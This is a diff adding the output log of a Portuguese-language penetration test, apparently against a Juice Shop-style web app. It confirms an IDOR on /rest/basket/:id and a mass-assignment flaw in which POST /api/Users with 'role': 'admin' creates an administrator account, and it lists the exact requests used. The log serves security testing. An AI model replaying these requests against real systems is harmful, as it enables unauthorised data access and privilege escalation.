@@ -1,0 +1,23 @@
+==============================================================================
+TESTE DE VERIFICAÇÃO DEFENSIVA — PTES (Privilege Escalation & Acesso Cruzado a Carrinho)
+==============================================================================
+[Setup] Usuário A: id=29, basket_id=9
+[Setup] Usuário B: id=30, basket_id=10
+
+--- Parte 1: Acesso Horizontal Cruzado (GET /rest/basket/:id) ---
+  GET /rest/basket/10 (token de A) -> HTTP 200
+  -> FALHA DE AUTORIZAÇÃO: Carrinho de B retornado (id=10, UserId=30)
+
+--- Parte 2: Testes de Escalonamento de Privilégio via Campos Extras (PTES) ---
+  [2.1] GET /rest/basket/10 com params/body {'role': 'admin', 'isAdmin': True, 'UserId': 30} -> HTTP 200 (Endpoint já não valida propriedade do carrinho; campos extras ignorados sem erro)
+  [2.2] PUT /api/Users/29 com {'role': 'admin', 'isAdmin': True} -> HTTP 401 | role resultante=None
+  [2.3] PUT /api/Users/30 (autenticado como A) com {'role': 'admin', 'UserId': 30} -> HTTP 401
+  [2.4] POST /api/Users com Mass Assignment ('role': 'admin', 'isAdmin': True) -> HTTP 201 | role atribuído='admin'
+
+==============================================================================
+RESUMO DA AVALIAÇÃO PTES (Acesso Cruzado e Escalonamento de Privilégio)
+==============================================================================
+1. Acesso cruzado ao carrinho (/rest/basket/:id) : VULNERÁVEL (HTTP 200 - IDOR confirmado)
+2. Escalonamento de privilégio via campos extras : 1 vulnerabilidade(s) confirmada(s)
+   - ACHADO CRÍTICO: Mass Assignment em POST /api/Users aceitou 'role': 'admin' na criação de usuário, concedendo privilégio administrativo!
+==============================================================================
